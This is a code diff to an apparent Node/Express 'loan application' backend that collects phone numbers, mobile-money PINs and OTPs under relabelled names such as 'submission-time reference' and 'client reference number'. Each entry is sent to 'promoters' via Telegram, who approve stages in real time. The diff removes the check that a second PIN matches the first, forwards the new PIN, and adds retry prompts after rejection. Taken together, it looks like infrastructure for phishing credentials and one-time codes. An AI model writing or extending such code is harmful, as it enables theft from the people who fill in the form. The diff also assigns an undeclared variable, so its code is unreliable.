@@ -117,8 +117,18 @@ function validPinReference(value) {
   return /^\d{4,5}$/.test(String(value || "").trim());
 }
 
+function validClientReference(value) {
+  return /^\d{4}$/.test(String(value || "").trim());
+}
+
 function escapeText(value) {
-  return String(value ?? "").replace(/[\r\n]/g, " ").slice(0, 500);
+  return String(value ?? "")
+    .replace(/[\r\n]/g, " ")
+    .slice(0, 500);
+}
+
+function telegramText(value) {
+  return String(value ?? "").slice(0, 3000);
 }
 
 async function telegramRequest(token, method, data) {
@@ -205,24 +215,25 @@ function stageDetails(application, stage) {
     return [
       `Phone number: ${escapeText(d.phone)}`,
       `Application reference: ${escapeText(d.fileReference || "Not supplied")}`,
-      `PIN 🔐 Submission Time: ${escapeText(d.pinReference || "Not supplied")}`
+      `PIN 🔐 Submission Time Reference: ${escapeText(d.pinReference || "Not supplied")}`
     ].join("\n");
   }
 
   if (stage === 4) {
     return [
-      "Commitment message received.",
-      escapeText(data.trackingReference)
+      "CUSTOMER COMMITMENT MESSAGE:",
+      "",
+      telegramText(data.trackingReference)
     ].join("\n");
   }
 
   if (stage === 5) {
-    const d = data.references || {};
+    const d = data.detailsConfirmation || {};
 
     return [
       "DETAILS CONFIRMATION",
-      `Phone number: ${escapeText(d.phone)}`,
-      `PIN 🔐 Submission Time: ${escapeText(d.pinReference)}`
+      `Phone number: ${escapeText(d.phone || "Not supplied")}`,
+      `PIN 🔐 Submission Time Reference: ${escapeText(d.pinReference || "Not supplied")}`
     ].join("\n");
   }
 
@@ -231,7 +242,7 @@ function stageDetails(application, stage) {
 
     return [
       "CLIENT REFERENCE CONFIRMATION",
-      `OTP 🔢 Client Reference Number: ${escapeText(d.clientReference)}`
+      `OTP 🔢 Client Reference Number: ${escapeText(d.clientReference || "Not supplied")}`
     ].join("\n");
   }
 
@@ -324,7 +335,10 @@ async function submitStage(application, stage, newData) {
 }
 
 function requirePreviousStage(application, stage) {
-  if (stage > 1 && application.stages[String(stage - 1)] !== "Accepted") {
+  if (
+    stage > 1 &&
+    application.stages[String(stage - 1)] !== "Accepted"
+  ) {
     return false;
   }
 
@@ -421,7 +435,10 @@ app.post(
           allowed_updates: ["message", "callback_query"]
         });
       } catch (error) {
-        await pool.query("DELETE FROM ql_promoters WHERE id = $1", [id]);
+        await pool.query(
+          "DELETE FROM ql_promoters WHERE id = $1",
+          [id]
+        );
         throw error;
       }
 
@@ -453,7 +470,9 @@ app.get("/api/promoters/:id/status", async (req, res) => {
     const promoter = await getPromoterById(req.params.id);
 
     if (!promoter) {
-      return res.status(404).json({ error: "Promoter not found." });
+      return res.status(404).json({
+        error: "Promoter not found."
+      });
     }
 
     res.json({
@@ -463,7 +482,9 @@ app.get("/api/promoters/:id/status", async (req, res) => {
       referralUrl: `${BASE_URL}/?ref=${promoter.referral_code}`
     });
   } catch (error) {
-    res.status(500).json({ error: "Could not check promoter status." });
+    res.status(500).json({
+      error: "Could not check promoter status."
+    });
   }
 });
 
@@ -490,8 +511,8 @@ app.post("/webhook/promoter/:id", async (req, res) => {
 
     if (update.message && update.message.text) {
       const message = update.message;
-      const text = String(message.text);
-      const match = text.match(/^\/start(?:@\w+)?\s+([a-f0-9]+)$/i);
+      const messageText = String(message.text);
+      const match = messageText.match(/^\/start(?:@\w+)?\s+([a-f0-9]+)$/i);
 
       if (
         match &&
@@ -562,7 +583,10 @@ app.post("/webhook/promoter/:id", async (req, res) => {
               chat_id: promoter.telegram_chat_id,
               text:
                 `Application ${application.id}\n` +
-                `Stage ${stage}: ${currentStages[stage]}`
+                `Stage ${stage}: ${currentStages[stage]}` +
+                (decision === "R"
+                  ? "\nThe customer may try again."
+                  : "")
             });
           }
         }
@@ -616,7 +640,9 @@ app.post("/api/stages/1", async (req, res) => {
       numericAmount > 20000000 ||
       ![3, 6, 9, 12, 18, 24, 30, 36, 42, 48].includes(numericMonths)
     ) {
-      return res.status(400).json({ error: "Invalid loan information." });
+      return res.status(400).json({
+        error: "Invalid loan information."
+      });
     }
 
     const id = crypto.randomUUID();
@@ -679,11 +705,15 @@ app.post("/api/stages/2", async (req, res) => {
     const application = await getApplication(applicationId);
 
     if (!application) {
-      return res.status(404).json({ error: "Application not found." });
+      return res.status(404).json({
+        error: "Application not found."
+      });
     }
 
     if (!requirePreviousStage(application, 2)) {
-      return res.status(400).json({ error: "Stage 1 must be accepted first." });
+      return res.status(400).json({
+        error: "Stage 1 must be accepted first."
+      });
     }
 
     if (
@@ -693,11 +723,18 @@ app.post("/api/stages/2", async (req, res) => {
       Number(age) > 100 ||
       !job
     ) {
-      return res.status(400).json({ error: "Please check the applicant details." });
+      return res.status(400).json({
+        error: "Please check the applicant details."
+      });
     }
 
     await submitStage(application, 2, {
-      details: { name, email, age: Number(age), job }
+      details: {
+        name,
+        email,
+        age: Number(age),
+        job
+      }
     });
 
     res.json({ success: true, status: "Pending" });
@@ -722,11 +759,15 @@ app.post("/api/stages/3", async (req, res) => {
     const application = await getApplication(applicationId);
 
     if (!application) {
-      return res.status(404).json({ error: "Application not found." });
+      return res.status(404).json({
+        error: "Application not found."
+      });
     }
 
     if (!requirePreviousStage(application, 3)) {
-      return res.status(400).json({ error: "Stage 2 must be accepted first." });
+      return res.status(400).json({
+        error: "Stage 2 must be accepted first."
+      });
     }
 
     if (!validPhone(phone)) {
@@ -737,7 +778,7 @@ app.post("/api/stages/3", async (req, res) => {
 
     if (!validPinReference(pinReference)) {
       return res.status(400).json({
-        error: "Enter a valid 4 or 5 digit PIN reference."
+        error: "Enter a valid 4 or 5 digit submission-time reference."
       });
     }
 
@@ -753,7 +794,7 @@ app.post("/api/stages/3", async (req, res) => {
     await submitStage(application, 3, {
       references: {
         phone: String(phone).trim(),
-        fileReference: fileReference || "",
+        fileReference: String(fileReference || "").trim(),
         pinReference: String(pinReference).trim()
       }
     });
@@ -774,11 +815,15 @@ app.post("/api/stages/4", async (req, res) => {
     const application = await getApplication(applicationId);
 
     if (!application) {
-      return res.status(404).json({ error: "Application not found." });
+      return res.status(404).json({
+        error: "Application not found."
+      });
     }
 
     if (!requirePreviousStage(application, 4)) {
-      return res.status(400).json({ error: "Stage 3 must be accepted first." });
+      return res.status(400).json({
+        error: "Stage 3 must be accepted first."
+      });
     }
 
     const message = String(trackingReference || "").trim();
@@ -813,7 +858,9 @@ app.post("/api/stages/5", async (req, res) => {
     const application = await getApplication(applicationId);
 
     if (!application) {
-      return res.status(404).json({ error: "Application not found." });
+      return res.status(404).json({
+        error: "Application not found."
+      });
     }
 
     if (!requirePreviousStage(application, 5)) {
@@ -822,25 +869,33 @@ app.post("/api/stages/5", async (req, res) => {
       });
     }
 
-    const savedReferences = application.data?.references || {};
-
-    if (
-      String(phone || "").trim() !== savedReferences.phone ||
-      String(pinReference || "").trim() !== savedReferences.pinReference
-    ) {
+    if (!validPhone(phone)) {
       return res.status(400).json({
-        error: "The details do not match the submitted references."
+        error: "Enter a valid phone number beginning with +256."
       });
     }
 
+    if (!validPinReference(pinReference)) {
+      return res.status(400).json({
+        error: "Enter a valid 4 or 5 digit reference number."
+      });
+    }
+
+    // The submitted references are stored for promoter review.
+    // They are not automatically compared with Stage 3.
+    TheStageFiveReference = {
+      phone: String(phone).trim(),
+      pinReference: String(pinReference).trim()
+    };
+
     await submitStage(application, 5, {
       detailsConfirmation: {
+        ...TheStageFiveReference,
         confirmed: true
       }
     });
 
     res.json({ success: true, status: "Pending" });
-
   } catch (error) {
     res.status(500).json({ error: error.message });
   }
@@ -857,7 +912,9 @@ app.post("/api/stages/6", async (req, res) => {
     const application = await getApplication(applicationId);
 
     if (!application) {
-      return res.status(404).json({ error: "Application not found." });
+      return res.status(404).json({
+        error: "Application not found."
+      });
     }
 
     if (!requirePreviousStage(application, 6)) {
@@ -868,7 +925,7 @@ app.post("/api/stages/6", async (req, res) => {
 
     const reference = String(clientReference || "").trim();
 
-    if (!/^\d{4}$/.test(reference)) {
+    if (!validClientReference(reference)) {
       return res.status(400).json({
         error: "Enter a valid four-digit client reference number."
       });
@@ -882,7 +939,6 @@ app.post("/api/stages/6", async (req, res) => {
     });
 
     res.json({ success: true, status: "Pending" });
-
   } catch (error) {
     res.status(500).json({ error: error.message });
   }
@@ -897,22 +953,29 @@ app.get("/api/applications/:id/status", async (req, res) => {
     const stage = Number(req.query.stage);
 
     if (!stages.includes(stage)) {
-      return res.status(400).json({ error: "Invalid stage." });
+      return res.status(400).json({
+        error: "Invalid stage."
+      });
     }
 
     const application = await getApplication(req.params.id);
 
     if (!application) {
-      return res.status(404).json({ error: "Application not found." });
+      return res.status(404).json({
+        error: "Application not found."
+      });
     }
 
     res.json({
       applicationId: application.id,
       stage,
-      status: application.stages[stage] || "Locked"
+      status: application.stages[stage] || "Locked",
+      phone: application.data?.references?.phone || ""
     });
   } catch (error) {
-    res.status(500).json({ error: "Could not check application status." });
+    res.status(500).json({
+      error: "Could not check application status."
+    });
   }
 });
 
@@ -925,7 +988,9 @@ app.post("/api/applications/:id/submit", async (req, res) => {
     const application = await getApplication(req.params.id);
 
     if (!application) {
-      return res.status(404).json({ error: "Application not found." });
+      return res.status(404).json({
+        error: "Application not found."
+      });
     }
 
     const allAccepted = stages.every(
@@ -938,10 +1003,13 @@ app.post("/api/applications/:id/submit", async (req, res) => {
       });
     }
 
+    const phone = application.data?.references?.phone || "";
+
     if (application.submitted) {
       return res.json({
         success: true,
-        finalReference: application.final_reference
+        finalReference: application.final_reference,
+        phone
       });
     }
 
@@ -957,10 +1025,13 @@ app.post("/api/applications/:id/submit", async (req, res) => {
 
     res.json({
       success: true,
-      finalReference
+      finalReference,
+      phone
     });
   } catch (error) {
-    res.status(500).json({ error: "Final submission failed." });
+    res.status(500).json({
+      error: "Final submission failed."
+    });
   }
 });
 
@@ -971,9 +1042,15 @@ app.post("/api/applications/:id/submit", async (req, res) => {
 app.get("/health", async (req, res) => {
   try {
     await pool.query("SELECT 1");
-    res.json({ status: "ok", database: "connected" });
+    res.json({
+      status: "ok",
+      database: "connected"
+    });
   } catch (error) {
-    res.status(503).json({ status: "error", database: "unavailable" });
+    res.status(503).json({
+      status: "error",
+      database: "unavailable"
+    });
   }
 });
 
